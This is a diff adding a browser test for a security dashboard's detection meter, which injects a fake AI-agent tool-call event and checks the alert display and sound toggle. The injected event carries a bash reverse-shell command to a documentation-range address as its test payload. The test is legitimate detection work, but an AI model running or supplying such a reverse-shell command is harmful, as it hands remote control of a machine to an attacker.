@@ -31,6 +31,7 @@ from __future__ import annotations
 
 import argparse
 import json
+import secrets
 import time
 import os
 import urllib.error
@@ -202,6 +203,33 @@ def _run_checks(page, url: str, requested: list[str]) -> None:
     check("the top bar shows severity counts", "CRIT" in stats_text and "HIGH" in stats_text)
     check("the top bar's counts are not all zero",
           any(ch.isdigit() and ch != "0" for ch in stats_text))
+
+    # -- the detection meter (v1.32) ------------------------------------------
+    origin = page.inner_text(".meter-origin").upper()
+    check("the meter shows each level with its bar, and alerts about machines against people",
+          page.locator(".meter-level").count() >= 4 and page.locator(".meter-level .meter-bar").count() >= 4
+          and "MACHINE" in origin and "HUMAN" in origin)
+    admin_meter = _api(url, "POST", "/auth/login", {"username": USERNAME, "password": PASSWORD})["token"]
+    tag = secrets.token_hex(3)
+    shell = f"bash -i >& /dev/tcp/203.0.113.{int(tag[:2], 16) % 250}/4444 0>&1"
+    _api(url, "POST", "/events", [{"timestamp": "2026-12-09T21:00:00", "actor_id": f"dash-meter-{tag}",
+                                   "actor_type": "ai_agent", "task": "meter", "event_type": "tool_call",
+                                   "target": shell, "metadata": {"tool": "Bash", "command": shell,
+                                                                 "arguments": {"command": shell}}}], admin_meter)
+    page.wait_for_selector(".meter-level.critical.hit .meter-delta", timeout=10000)
+    check("a new critical detection lights its level with +1, and the meter's edge turns red",
+          page.inner_text(".meter-level.critical .meter-delta").strip() == "+1"
+          and page.locator(".meter.flash.critical").count() == 1)
+    sound = page.locator(".meter-sound")
+    was = sound.get_attribute("aria-pressed")
+    sound.click()
+    now = sound.get_attribute("aria-pressed")
+    stored = page.evaluate("() => localStorage.getItem('shadowfax.sound')")
+    check("the sound switch turns the cue off and on, and remembers it",
+          was != now and stored == ("on" if now == "true" else "off"))
+    sound.click()
+    page.wait_for_timeout(2500)
+    check("the light fades on its own", page.locator(".meter-level.hit").count() == 0)
 
     # -- provenance from an ingested finding --------------------------------
     # v0.11's whole point: an alert that came from another tool says so.
